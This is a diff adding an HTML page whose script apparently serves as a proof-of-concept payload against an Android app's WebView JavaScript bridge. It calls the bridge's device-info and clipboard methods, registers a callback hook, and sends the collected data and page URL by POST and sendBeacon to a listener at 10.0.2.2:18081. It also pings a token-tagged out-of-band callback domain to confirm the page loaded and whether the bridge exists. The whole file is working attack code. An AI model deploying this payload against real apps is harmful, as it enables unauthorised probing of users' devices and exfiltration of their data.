@@ -1,0 +1,28 @@
+<!doctype html><html><head><meta name="viewport" content="width=device-width"></head><body style="font:12px monospace;padding:8px"><pre id="o">run</pre>
+<script>
+var Q=new URLSearchParams(location.search);
+var NONCE=Q.get('n')||'0';
+var MARK='sample-'+NONCE;
+var TOKEN='7f4a77f248a4ab9d62e1eb450096cb93';
+var out=[];
+function L(s){out.push(String(s).slice(0,300));try{document.getElementById('o').textContent=out.join('\n');}catch(e){}try{console.log('sample-probe '+String(s));}catch(e){}}
+function P(tag){
+  var body=JSON.stringify({mark:MARK,tag:tag,href:location.href.slice(0,160),log:out.join(' | ')});
+  try{fetch('http://10.0.2.2:18081/r',{method:'POST',body:body}).then(function(r){L('post='+tag+':'+r.status);}).catch(function(e){L('postERR='+tag+':'+e);});}catch(e){L('postEXC='+tag+':'+e);}
+  try{navigator.sendBeacon('http://10.0.2.2:18081/b',body);}catch(e){}
+}
+window.callWebView=function(m){L('CBW='+JSON.stringify(m).slice(0,300));};
+L('href='+location.href.slice(0,80));
+L('Android='+typeof window.Android);
+var A=window.Android;
+if(A){
+  try{L('ver='+A.getAppVersion());}catch(e){L('verERR='+e);}
+  try{L('model='+A.getDeviceModel());}catch(e){L('modelERR='+e);}
+  try{L('os='+A.getOsVersion());}catch(e){L('osERR='+e);}
+  try{A.copyToClipboard(MARK);L('clip=ok');}catch(e){L('clipERR='+e);}
+}else{L('bridge-absent');}
+L('mark='+MARK);
+new Image().src='http://'+TOKEN+'.oob.dreamxy.net/loaded-'+NONCE+'.png';
+P('t1');
+setTimeout(function(){P('t2');new Image().src='http://'+TOKEN+'.oob.dreamxy.net/bridge-'+NONCE+'-'+(A?'yes':'no')+'.png';},6000);
+</script></body></html>
